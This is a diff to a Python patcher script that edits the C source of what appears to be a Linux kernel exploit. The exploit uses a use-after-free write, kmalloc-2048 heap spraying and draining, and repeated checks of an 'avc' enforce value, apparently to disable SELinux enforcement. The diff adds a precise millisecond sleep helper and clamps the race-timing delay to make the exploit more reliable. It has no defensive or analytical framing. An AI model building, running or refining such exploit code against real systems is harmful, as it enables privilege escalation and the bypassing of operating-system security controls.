@@ -1081,6 +1081,24 @@ def main():
             die("expected exactly 1 occurrence, got %d: %r" % (n, old[:70]))
         text = text.replace(old, new)
 
+    # Exact millisecond sleep helper before direct_uaf_write_ex.
+    _sleep_old = "static int direct_uaf_write_ex("
+    _sleep_new = """static void sleep_ms_exact(long ms) {
+    if (ms <= 0)
+        return;
+    struct timespec ts;
+
+    ts.tv_sec = ms / 1000;
+    ts.tv_nsec = (ms % 1000) * 1000000L;
+    while (nanosleep(&ts, &ts) != 0 && errno == EINTR) {
+    }
+}
+
+static int direct_uaf_write_ex("""
+    if text.count(_sleep_old) != 1:
+        die("direct_uaf_write_ex anchor not found")
+    text = text.replace(_sleep_old, _sleep_new)
+
     # Spray drain before each spray_spread (fixes full kmalloc-2048
     # slab after the first direct_uaf_write_syn).
     _sd_old = (
@@ -1653,9 +1671,11 @@ def main():
                 if (avc_sched[idx].delay_ms > 0)
                     cur_delay = avc_sched[idx].delay_ms;
             }
+            if (cur_delay < 5)   cur_delay = 5;
+            if (cur_delay > 500) cur_delay = 500;
             if (avc_sched_n > 0)
-                printf("[*] avc: hybrid round=%d cur_mode=%d (sched_n=%d)\n",
-                       round + 1, cur_mode, avc_sched_n);
+                printf("[*] avc: hybrid round=%d cur_mode=%d cur_delay=%d (sched_n=%d)\n",
+                       round + 1, cur_mode, cur_delay, avc_sched_n);
 
             if (cur_mode == 0) {
                 int ci = rep_n - 1;
@@ -1663,7 +1683,7 @@ def main():
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
-                usleep(cur_delay * 1000);
+                sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: newest-cand[%d] enforce=%u\n",
@@ -1676,7 +1696,7 @@ def main():
                                            spread_ms);
                     spray_drain();
                 }
-                usleep(cur_delay * 1000);
+                sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: allcand(%d) sweep enforce=%u\n",
@@ -1689,7 +1709,7 @@ def main():
                         (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                                spread_ms);
                         spray_drain();
-                        usleep(cur_delay * 1000);
+                        sleep_ms_exact(cur_delay);
                         if (write(go, "R", 1) != 1)
                             break;
                         if (read_full(st, &enf, sizeof(enf)) != 0)
@@ -1703,7 +1723,7 @@ def main():
                 (void)direct_uaf_write(rb.cand[0] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
-                usleep(cur_delay * 1000);
+                sleep_ms_exact(cur_delay);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: classic[0] enforce=%u\n", enf);
